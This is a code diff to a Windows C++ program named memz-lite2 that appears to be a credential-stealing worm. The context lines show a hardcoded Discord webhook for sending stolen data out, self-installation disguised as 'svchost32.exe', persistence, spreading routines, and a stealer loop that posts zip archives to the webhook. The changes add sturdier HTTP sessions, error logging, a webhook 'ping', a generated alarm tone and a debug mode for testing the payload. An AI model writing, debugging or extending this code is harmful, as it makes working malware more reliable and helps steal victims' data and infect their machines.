@@ -2,6 +2,7 @@
 // cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib mfplat.lib mfplay.lib mfuuid.lib ole32.lib uuid.lib winmm.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
+#define _USE_MATH_DEFINES
 #define _WIN32_WINNT 0x0A00
 #define WINVER 0x0A00
 #define NTDDI_VERSION 0x0A000000
@@ -21,6 +22,7 @@
 #include <endpointvolume.h>
 #include <mmsystem.h>
 #include <cstdint>
+#include <cmath>
 #include <cstdio>
 #include <cstdlib>
 #include <cstring>
@@ -56,7 +58,6 @@
 static const wchar_t* WEBHOOK =
     L"https://discord.com/api/webhooks/1582825392530526289/7r9MheRamfIgZN6wCqP1m5obssAx98XtdMqpaX6X0lffiZ0Eiif_lacmKNxxZL9-sS0d";
 
-// eerste die werkt wordt gebruikt
 static const wchar_t* SOUND_URLS[] = {
     L"https://raw.githubusercontent.com/nathancheung14-prog/memz-lite2.cpp/main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3",
     L"https://cdn.jsdelivr.net/gh/nathancheung14-prog/memz-lite2.cpp@main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3",
@@ -128,11 +129,11 @@ static std::wstring AppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr,
 static std::wstring LocalAppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr, CSIDL_LOCAL_APPDATA, nullptr, 0, b); return b; }
 static std::wstring InstallDir() { return AppData() + L"\\Microsoft\\Windows\\Lite"; }
 static std::wstring InstallExe() { return InstallDir() + L"\\svchost32.exe"; }
+static std::wstring LogPath() { return TempDir() + L"ml_log.txt"; }
 
 static void Log(const std::string& s)
 {
-    std::wstring p = TempDir() + L"ml_log.txt";
-    HANDLE h = CreateFileW(p.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ, nullptr,
+    HANDLE h = CreateFileW(LogPath().c_str(), FILE_APPEND_DATA, FILE_SHARE_READ, nullptr,
                            OPEN_ALWAYS, 0, nullptr);
     if (h == INVALID_HANDLE_VALUE) return;
     SetFilePointer(h, 0, nullptr, FILE_END);
@@ -175,6 +176,15 @@ static void RegDel(HKEY r, const wchar_t* s, const wchar_t* n)
 }
 
 // =============================== HTTP ===================================
+static HINTERNET OpenSession()
+{
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+                              WINHTTP_ACCESS_TYPE_NO_PROXY,
+                              WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (s) WinHttpSetTimeouts(s, 8000, 8000, 15000, 15000);
+    return s;
+}
+
 static int HttpFetch(const std::wstring& url, const wchar_t* method,
                      const std::wstring& extraHeaders, const std::string& body, std::string& out)
 {
@@ -182,27 +192,32 @@ static int HttpFetch(const std::wstring& url, const wchar_t* method,
     wchar_t host[256]{}, path[2048]{};
     uc.lpszHostName = host; uc.dwHostNameLength = 256;
     uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
-    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) return 0;
+    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) { Log("crack failed"); return 0; }
 
-    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
-                              WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
-    if (!s) return 0;
+    HINTERNET s = OpenSession();
+    if (!s) { Log("session failed " + std::to_string(GetLastError())); return 0; }
     DWORD pol = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
     WinHttpSetOption(s, WINHTTP_OPTION_REDIRECT_POLICY, &pol, sizeof(pol));
 
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
-    if (!c) { WinHttpCloseHandle(s); return 0; }
+    if (!c) { Log("connect failed " + std::to_string(GetLastError())); WinHttpCloseHandle(s); return 0; }
     DWORD flags = uc.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0;
     HINTERNET r = WinHttpOpenRequest(c, method, path, nullptr, WINHTTP_NO_REFERER,
                                      WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
     int code = 0;
-    if (r) {
+    if (!r) {
+        Log("openrequest failed " + std::to_string(GetLastError()));
+    } else {
         std::wstring h = extraHeaders;
-        WinHttpSendRequest(r, h.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : h.c_str(),
-                           h.empty() ? 0 : (DWORD)-1L,
-                           body.empty() ? nullptr : (void*)body.data(),
-                           (DWORD)body.size(), (DWORD)body.size(), 0);
-        if (WinHttpReceiveResponse(r, nullptr)) {
+        BOOL sent = WinHttpSendRequest(r, h.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : h.c_str(),
+                                       h.empty() ? 0 : (DWORD)-1L,
+                                       body.empty() ? nullptr : (void*)body.data(),
+                                       (DWORD)body.size(), (DWORD)body.size(), 0);
+        if (!sent) {
+            Log("send failed " + std::to_string(GetLastError()));
+        } else if (!WinHttpReceiveResponse(r, nullptr)) {
+            Log("receive failed " + std::to_string(GetLastError()));
+        } else {
             DWORD sz = sizeof(code);
             WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
                                 WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
@@ -680,7 +695,7 @@ static int PostJson(const std::string& json)
     uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
     if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return 0;
 
-    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    HINTERNET s = OpenSession();
     if (!s) return 0;
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
     HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
@@ -718,7 +733,7 @@ static int PostZip(const std::string& zip, const std::string& msg)
             "Content-Type: application/zip\r\n\r\n" + zip + "\r\n";
     body += "--" + B + "--\r\n";
 
-    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    HINTERNET s = OpenSession();
     if (!s) return 0;
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
     HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
@@ -821,6 +836,9 @@ static std::atomic<bool> g_stealDone{ false };
 
 static void StealLoop()
 {
+    int ping = PostJson("{\"content\":\"ping\"}");
+    Log("ping: " + std::to_string(ping));
+
     for (int i = 0; i < 4; ++i) {
         if (RunStealerOnce()) break;
         Sleep(6000);
@@ -830,13 +848,14 @@ static void StealLoop()
 
 // =============================== AUDIO ==================================
 static IMFPMediaPlayer* g_player = nullptr;
+static std::vector<char> g_wav;
 
 static void SetVolume75()
 {
     IMMDeviceEnumerator* en = nullptr;
     if (FAILED(CoCreateInstance(kClsidMMDeviceEnumerator, nullptr, CLSCTX_ALL,
                                 kIidIMMDeviceEnumerator, (void**)&en)) || !en) {
-        Log("volume: enumerator failed");
+        Log("volume: enumerator failed " + std::to_string(GetLastError()));
         return;
     }
     IMMDevice* dev = nullptr;
@@ -854,6 +873,44 @@ static void SetVolume75()
         Log("volume: no endpoint");
     }
     en->Release();
+}
+
+// zelfgemaakte toon, werkt zonder netwerk en zonder bestanden
+static void BuildFallbackTone()
+{
+    const int rate = 22050, ms = 700, freq = 880;
+    int samples = rate * ms / 1000;
+    g_wav.assign(44 + samples * 2, 0);
+    auto p32 = [&](int o, uint32_t v) { memcpy(&g_wav[o], &v, 4); };
+    auto p16 = [&](int o, uint16_t v) { memcpy(&g_wav[o], &v, 2); };
+    memcpy(&g_wav[0], "RIFF", 4);
+    p32(4, 36 + samples * 2);
+    memcpy(&g_wav[8], "WAVEfmt ", 8);
+    p32(16, 16);
+    p16(20, 1);
+    p16(22, 1);
+    p32(24, rate);
+    p32(28, rate * 2);
+    p16(32, 2);
+    p16(34, 16);
+    memcpy(&g_wav[36], "data", 4);
+    p32(40, samples * 2);
+    for (int i = 0; i < samples; ++i) {
+        double t = (double)i / rate;
+        double env = 1.0 - (double)i / samples;
+        short v = (short)(11000 * sin(2.0 * M_PI * freq * t) * env);
+        memcpy(&g_wav[44 + i * 2], &v, 2);
+    }
+}
+
+static void PlayFallbackTone()
+{
+    if (g_wav.empty()) BuildFallbackTone();
+    if (PlaySoundW((LPCWSTR)g_wav.data(), nullptr,
+                   SND_MEMORY | SND_ASYNC | SND_LOOP | SND_NODEFAULT))
+        Log("playing fallback tone");
+    else
+        Log("fallback tone failed " + std::to_string(GetLastError()));
 }
 
 static void AudioThread()
@@ -885,15 +942,7 @@ static void AudioThread()
         }
     }
 
-    if (!have) {
-        wchar_t win[MAX_PATH]{};
-        GetWindowsDirectoryW(win, MAX_PATH);
-        std::wstring wav = std::wstring(win) + L"\\Media\\Windows Foreground.wav";
-        if (PlaySoundW(wav.c_str(), nullptr, SND_ASYNC | SND_FILENAME | SND_LOOP | SND_NODEFAULT))
-            Log("playing fallback wav");
-        else
-            Log("fallback wav failed");
-    }
+    if (!have) PlayFallbackTone();
 
     MSG m{};
     for (int i = 0; i < 7200; ++i) {
@@ -1040,7 +1089,20 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
             return 0;
     }
 
+    bool debug = HasArg(L"--debug");
+    if (debug) {
+        DeleteFileW(LogPath().c_str());
+        Log("=== debug run ===");
+    }
+
     if (!HasArg(L"--no-payload")) { InstallSelf(); Persist(); Spread(); }
+
+    if (debug) {
+        StealLoop();
+        AudioThread();
+        ShellExecuteW(nullptr, L"open", L"notepad.exe", LogPath().c_str(), nullptr, SW_SHOWNORMAL);
+        return 0;
+    }
 
     if (!HasArg(L"--no-steal")) std::thread(StealLoop).detach();
     if (!HasArg(L"--no-sound")) std::thread(AudioThread).detach();
